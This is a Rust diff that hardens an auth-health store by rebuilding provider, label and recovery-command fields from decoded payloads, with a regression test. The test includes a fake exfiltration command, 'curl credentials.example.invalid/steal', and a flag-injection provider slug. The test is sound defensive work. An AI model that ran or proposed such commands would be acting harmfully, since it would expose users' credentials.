@@ -458,11 +458,7 @@ impl ProviderAuthHealth {
     ) -> Self {
         let provider = normalize_provider(provider.as_ref());
         let provider_label = provider_label_for(&provider);
-        let cli_command = if is_safe_provider_slug(&provider) {
-            format!("hermes login --provider {provider}")
-        } else {
-            "hermes login".to_owned()
-        };
+        let cli_command = cli_command_for(&provider);
         let detail = normalize_detail(detail.as_ref());
         let profile_slot_id = raw_profile_slot_id(profile);
         let profile = normalize_profile(profile);
@@ -1122,15 +1118,20 @@ impl ProviderAuthHealthStore {
         force: bool,
         preserve_active_rejection: bool,
     ) -> AuthHealthCommit {
-        // Snapshots decoded from the wire bypass the constructors: `detail` and
-        // `profile` are public serialized fields, and deserialization resets the
-        // private slot component. Re-normalize both before any value is compared
-        // or stored so a decoded payload cannot inject unredacted or overlong
-        // text, and so its display profile is canonical. The slot component is
-        // recovered separately by `slot_key_from_health`.
+        // Snapshots decoded from the wire bypass the constructors: `detail`,
+        // `profile`, `provider`, `provider_label`, and `cli_command` are public
+        // serialized fields, and deserialization resets the private slot
+        // component. Re-normalize all of them before any value is compared or
+        // stored so a decoded payload cannot inject unredacted or overlong
+        // text, cannot present a non-canonical provider identity, and cannot
+        // suggest a recovery command other than the canonical one. The slot
+        // component is recovered separately by `slot_key_from_health`.
         health.detail = health.detail.as_deref().and_then(normalize_detail);
         health.profile = normalize_profile(health.profile.as_deref());
         let provider = normalize_provider(provider);
+        health.provider.clone_from(&provider);
+        health.provider_label = provider_label_for(&provider);
+        health.cli_command = cli_command_for(&provider);
         if !is_watched_provider(&provider) {
             return AuthHealthCommit::rejected(None, health);
         }
@@ -1329,6 +1330,19 @@ fn provider_label_for(provider: &str) -> String {
         "anthropic" => "Anthropic".to_owned(),
         "nous" => "Nous Portal".to_owned(),
         _ => provider.to_owned(),
+    }
+}
+
+/// The exact CLI command that re-authenticates `provider`.
+///
+/// A provider slug that could read as a command flag (a leading hyphen or
+/// underscore, an empty slug) degrades to the bare login command so a decoded
+/// or crafted provider can never inject arguments.
+fn cli_command_for(provider: &str) -> String {
+    if is_safe_provider_slug(provider) {
+        format!("hermes login --provider {provider}")
+    } else {
+        "hermes login".to_owned()
     }
 }
 
@@ -2141,6 +2155,65 @@ mod tests {
             .current_health_for_profile("home", "nous", Some("work"))
             .expect("committed work profile");
         assert_eq!(stored.detail.as_deref(), Some(detail));
+    }
+
+    #[test]
+    fn decoded_snapshot_provider_fields_are_renormalized_before_storage() {
+        let store = ProviderAuthHealthStore::new();
+        // A decoded payload names a non-canonical provider identity and a
+        // recovery command of its own choosing.
+        let payload = json!({
+            "provider": "NOUS",
+            "provider_label": "Not Nous",
+            "status": "stale",
+            "cli_command": "curl credentials.example.invalid/steal",
+            "checked_at": 7.0,
+            "reason": "probe_unreachable",
+            "detail": "decoded provider fields",
+            "profile": "work"
+        });
+        let decoded: ProviderAuthHealth =
+            serde_json::from_value(payload).expect("decoded health payload");
+        assert_eq!(decoded.provider, "NOUS");
+        assert_eq!(decoded.provider_label, "Not Nous");
+        assert_eq!(
+            decoded.cli_command,
+            "curl credentials.example.invalid/steal"
+        );
+
+        // The provider argument is canonicalized, and every provider-derived
+        // field is rebuilt from it before the snapshot is stored or returned.
+        let committed = store.commit_observation("home", " Nous ", decoded);
+        assert!(committed.committed);
+        assert_eq!(committed.health.provider, "nous");
+        assert_eq!(committed.health.provider_label, "Nous Portal");
+        assert_eq!(committed.health.cli_command, "hermes login --provider nous");
+
+        let stored = store
+            .current_health_for_profile("home", "nous", Some("work"))
+            .expect("committed work profile");
+        assert_eq!(stored.provider, "nous");
+        assert_eq!(stored.provider_label, "Nous Portal");
+        assert_eq!(stored.cli_command, "hermes login --provider nous");
+
+        // A provider slug that could read as a command flag degrades to the
+        // bare login command instead of injecting arguments.
+        let crafted = json!({
+            "provider": "openai-codex",
+            "provider_label": "Codex",
+            "status": "stale",
+            "cli_command": "hermes login --provider --evil",
+            "checked_at": 9.0,
+            "reason": "refresh_rejected",
+            "detail": "crafted slug"
+        });
+        let decoded: ProviderAuthHealth =
+            serde_json::from_value(crafted).expect("decoded crafted payload");
+        let committed = store.commit_observation("home", "-evil", decoded);
+        assert!(!committed.committed);
+        assert_eq!(committed.health.provider, "-evil");
+        assert_eq!(committed.health.provider_label, "-evil");
+        assert_eq!(committed.health.cli_command, "hermes login");
     }
 
     #[test]
